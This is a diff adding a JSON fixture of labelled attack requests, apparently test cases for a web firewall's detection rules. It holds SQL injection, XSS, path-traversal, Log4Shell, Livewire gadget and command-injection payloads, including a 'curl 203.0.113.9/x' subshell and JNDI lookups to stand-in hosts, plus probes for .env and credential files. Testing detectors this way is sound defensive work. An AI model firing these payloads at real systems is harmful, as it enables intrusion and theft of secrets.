@@ -1,0 +1,322 @@
+[
+ {
+  "name": "sqli-union",
+  "method": "GET",
+  "uri": "/item?id=1+UNION+ALL+SELECT+1,user(),3--+-",
+  "headers": {},
+  "body": "",
+  "rule": "sqli"
+ },
+ {
+  "name": "sqli-sleep",
+  "method": "GET",
+  "uri": "/item?id=1%20AND%20SLEEP(5)",
+  "headers": {},
+  "body": "",
+  "rule": "sqli"
+ },
+ {
+  "name": "sqli-bool",
+  "method": "GET",
+  "uri": "/item?id=1'%20or%20'1'%3D'1",
+  "headers": {},
+  "body": "",
+  "rule": "sqli"
+ },
+ {
+  "name": "xss",
+  "method": "GET",
+  "uri": "/search?q=%3Cscript%3Ealert(1)%3C/script%3E",
+  "headers": {},
+  "body": "",
+  "rule": "xss"
+ },
+ {
+  "name": "xss-img",
+  "method": "GET",
+  "uri": "/search?q=%3Cimg%20src=x%20onerror=alert(1)%3E",
+  "headers": {},
+  "body": "",
+  "rule": "xss"
+ },
+ {
+  "name": "lfi",
+  "method": "GET",
+  "uri": "/view?file=../../../../etc/passwd",
+  "headers": {},
+  "body": "",
+  "rule": "path-traversal"
+ },
+ {
+  "name": "php-filter",
+  "method": "GET",
+  "uri": "/view?file=php://filter/convert.base64-encode/resource=index",
+  "headers": {},
+  "body": "",
+  "rule": "path-traversal"
+ },
+ {
+  "name": "dotenv",
+  "method": "GET",
+  "uri": "/.env",
+  "headers": {},
+  "body": "",
+  "rule": "sensitive-files"
+ },
+ {
+  "name": "dotenv-prod",
+  "method": "GET",
+  "uri": "/.env.production",
+  "headers": {},
+  "body": "",
+  "rule": "sensitive-files"
+ },
+ {
+  "name": "git-config",
+  "method": "GET",
+  "uri": "/.git/config",
+  "headers": {},
+  "body": "",
+  "rule": "sensitive-files"
+ },
+ {
+  "name": "phpunit",
+  "method": "GET",
+  "uri": "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
+  "headers": {},
+  "body": "",
+  "rule": "known-probes"
+ },
+ {
+  "name": "wpconfig-bak",
+  "method": "GET",
+  "uri": "/wp-config.php.bak",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "dump-sql",
+  "method": "GET",
+  "uri": "/dump.sql.gz",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "ua-sqlmap",
+  "method": "GET",
+  "uri": "/",
+  "headers": {
+   "User-Agent": "sqlmap/1.8#stable"
+  },
+  "body": "",
+  "rule": "scanners"
+ },
+ {
+  "name": "ua-nuclei",
+  "method": "GET",
+  "uri": "/",
+  "headers": {
+   "User-Agent": "Nuclei - Open-source project"
+  },
+  "body": "",
+  "rule": "scanners"
+ },
+ {
+  "name": "jndi-ua",
+  "method": "GET",
+  "uri": "/",
+  "headers": {
+   "User-Agent": "${jndi:ldap://x.y/a}"
+  },
+  "body": "",
+  "rule": "log4shell"
+ },
+ {
+  "name": "cmd-inj",
+  "method": "GET",
+  "uri": "/ping?host=1.1.1.1;cat%20/etc/passwd",
+  "headers": {},
+  "body": "",
+  "rule": "command-injection"
+ },
+ {
+  "name": "thinkphp",
+  "method": "GET",
+  "uri": "/index.php?s=/index/think/app/invokefunction&function=call_user_func_array&vars[0]=system",
+  "headers": {},
+  "body": "",
+  "rule": "command-injection"
+ },
+ {
+  "name": "php-cgi",
+  "method": "POST",
+  "uri": "/index.php?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded"
+  },
+  "body": "<?php system('id');",
+  "rule": "command-injection"
+ },
+ {
+  "name": "body-jndi",
+  "method": "POST",
+  "uri": "/api/x",
+  "headers": {
+   "Content-Type": "application/json"
+  },
+  "body": "{\"name\":\"${jndi:ldap://x.y/a}\"}",
+  "rule": "log4shell"
+ },
+ {
+  "name": "livewire-gadget",
+  "method": "POST",
+  "uri": "/livewire/update",
+  "headers": {
+   "Content-Type": "application/json"
+  },
+  "body": "{\"components\": [{\"snapshot\": \"{}\", \"updates\": {\"x\": [{\"__toString\": \"phpversion\"}, {\"class\": \"GuzzleHttp\\\\Psr7\\\\FnStream\", \"s\": \"clctn\"}], \"y\": \"system('id')\"}, \"calls\": []}]}",
+  "rule": "livewire"
+ },
+ {
+  "name": "lfi-backslash-encoded",
+  "method": "GET",
+  "uri": "/view?file=..%5C..%5C..%5Cstorage%5Clogs%5Claravel.log",
+  "headers": {},
+  "body": "",
+  "rule": "path-traversal"
+ },
+ {
+  "name": "lfi-double-encoded",
+  "method": "GET",
+  "uri": "/view?file=%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd",
+  "headers": {},
+  "body": "",
+  "rule": "path-traversal"
+ },
+ {
+  "name": "lfi-data-wrapper",
+  "method": "GET",
+  "uri": "/index.php?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8%2B&c=id",
+  "headers": {},
+  "body": "",
+  "rule": "path-traversal"
+ },
+ {
+  "name": "sqli-encoded-letters",
+  "method": "GET",
+  "uri": "/item?id=-1+%55NION+%53ELECT+1,user(),3--+-",
+  "headers": {},
+  "body": "",
+  "rule": "sqli"
+ },
+ {
+  "name": "sqli-tab",
+  "method": "GET",
+  "uri": "/item?id=-1%09UNION%09SELECT%091,2,3--%09-",
+  "headers": {},
+  "body": "",
+  "rule": "sqli"
+ },
+ {
+  "name": "sqli-encoded-comment",
+  "method": "GET",
+  "uri": "/item?id=-1+UNION%2F%2A%2A%2FSELECT%2F%2A%2A%2F1,2,3",
+  "headers": {},
+  "body": "",
+  "rule": "sqli"
+ },
+ {
+  "name": "sqli-double-quote",
+  "method": "GET",
+  "uri": "/item?name=x%22+OR+%221%22=%221",
+  "headers": {},
+  "body": "",
+  "rule": "sqli"
+ },
+ {
+  "name": "sqli-sleep-spaced",
+  "method": "GET",
+  "uri": "/item?id=1+AND+SLEEP+(5)",
+  "headers": {},
+  "body": "",
+  "rule": "sqli"
+ },
+ {
+  "name": "xss-autofocus",
+  "method": "GET",
+  "uri": "/search?q=%3Cinput%20autofocus%20onfocus=alert(document.cookie)%3E",
+  "headers": {},
+  "body": "",
+  "rule": "xss"
+ },
+ {
+  "name": "rce-subshell",
+  "method": "GET",
+  "uri": "/ping?host=$(curl+203.0.113.9/x)",
+  "headers": {},
+  "body": "",
+  "rule": "command-injection"
+ },
+ {
+  "name": "env-variant",
+  "method": "GET",
+  "uri": "/.env_backup",
+  "headers": {},
+  "body": "",
+  "rule": "sensitive-files"
+ },
+ {
+  "name": "git-credentials",
+  "method": "GET",
+  "uri": "/.git-credentials",
+  "headers": {},
+  "body": "",
+  "rule": "sensitive-files"
+ },
+ {
+  "name": "jndi-referer",
+  "method": "GET",
+  "uri": "/",
+  "headers": {
+   "Referer": "${jndi:ldap://203.0.113.9/a}"
+  },
+  "body": "",
+  "rule": "log4shell"
+ },
+ {
+  "name": "REDOS-then-lfi",
+  "method": "GET",
+  "uri": "/item?id=1+union/**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**//**/x&y=select&file=../../../../etc/passwd",
+  "headers": {},
+  "body": "",
+  "rule": "path-traversal"
+ },
+ {
+  "name": "livewire-key-escaped",
+  "method": "POST",
+  "uri": "/livewire/update",
+  "headers": {
+   "Content-Type": "application/json"
+  },
+  "body": "{\"components\": [{\"snapshot\": \"{\\\"data\\\":{\\\"a\\\":[[],{\\\"class\\\":\\\"\\\\u0047uzzleHttp\\\\\\\\Psr7\\\\\\\\FnStream\\\",\\\"s\\\":\\\"clctn\\\"}]}}\", \"updates\": {}, \"calls\": []}]}",
+  "rule": "livewire-key"
+ },
+ {
+  "name": "dotenv-double-slash",
+  "method": "GET",
+  "uri": "//.env",
+  "headers": {},
+  "body": "",
+  "rule": "sensitive-files"
+ },
+ {
+  "name": "dotenv-dots",
+  "method": "GET",
+  "uri": "/x/../.env",
+  "headers": {},
+  "body": "",
+  "rule": "sensitive-files"
+ }
+]
